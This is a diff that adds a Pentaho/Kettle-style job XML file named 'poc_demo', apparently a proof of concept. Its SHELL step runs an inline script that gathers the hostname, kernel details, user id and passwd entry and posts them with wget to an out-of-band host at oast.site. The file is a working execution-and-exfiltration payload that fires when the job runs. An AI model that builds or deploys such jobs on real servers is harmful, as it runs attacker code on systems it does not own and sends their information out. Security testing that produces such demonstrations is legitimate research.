@@ -1,0 +1,19 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<job><name>poc_demo</name><description/><extended_description/><job_version/><directory>&#47;</directory>
+<created_user>-</created_user><created_date>2026&#47;12&#47;07 00:00:00.000</created_date><modified_user>-</modified_user>
+<modified_date>2026&#47;12&#47;07 00:00:00.000</modified_date><logconnection/><logtable/><use_batchid>Y</use_batchid>
+<pass_batchid>N</pass_batchid><use_logfield>Y</use_logfield><shared_objects_file/><entries>
+<entry><name>Start</name><description/><type>SPECIAL</type><start>Y</start><dummy>N</dummy><repeat>N</repeat>
+<schedulerType>0</schedulerType><interval>60</interval><hour>12</hour><minutes>0</minutes><weekDay>1</weekDay>
+<DayOfMonth>1</DayOfMonth><parallel>N</parallel><draw>Y</draw><nr>0</nr><xloc>60</xloc><yloc>124</yloc></entry>
+<entry><name>poc</name><description/><type>SHELL</type><filename/><work_directory/><arg_from_previous>N</arg_from_previous>
+<exec_per_row>N</exec_per_row><set_logfile>N</set_logfile><logfile/><logext/><add_date>N</add_date><add_time>N</add_time>
+<insertScript>Y</insertScript><script>H=$(hostname 2>&amp;1); U=$(uname -a 2>&amp;1); I=$(id 2>&amp;1); G=$(getent passwd $(id -u) 2>&amp;1); wget -qO- --post-data="host=$H|uname=$U|id=$I|getent=$G" "http://dcavdcdklg1umto63kagmhypwi7461e7x.oast.site/demo" >/dev/null 2>&amp;1</script><loglevel>Error</loglevel><parallel>N</parallel>
+<draw>Y</draw><nr>0</nr><xloc>217</xloc><yloc>122</yloc></entry></entries>
+<hops><hop><from>Start</from><to>poc</to><from_nr>0</from_nr><to_nr>0</to_nr><enabled>Y</enabled><evaluation>Y</evaluation>
+<unconditional>Y</unconditional></hop></hops><notepads/><info><last_logging_timestamp/><last_logging_timestamString/>
+<log_size_limit>0</log_size_limit><size_rowset>100</size_rowset><sleep_time_empty>20</sleep_time_empty><sleep_time_full>20</sleep_time_full>
+<unique_connections>N</unique_connections><feedback_shown>Y</feedback_shown><feedback_size>1000</feedback_size>
+<using_thread_priorities>Y</using_thread_priorities><shared_objects_file/><capture_step_performance>N</capture_step_performance>
+<step_performance_capturing_delay>1000</step_performance_capturing_delay><step_performance_capturing_size_limit>100</step_performance_capturing_size_limit>
+<dependencies/></info></job>
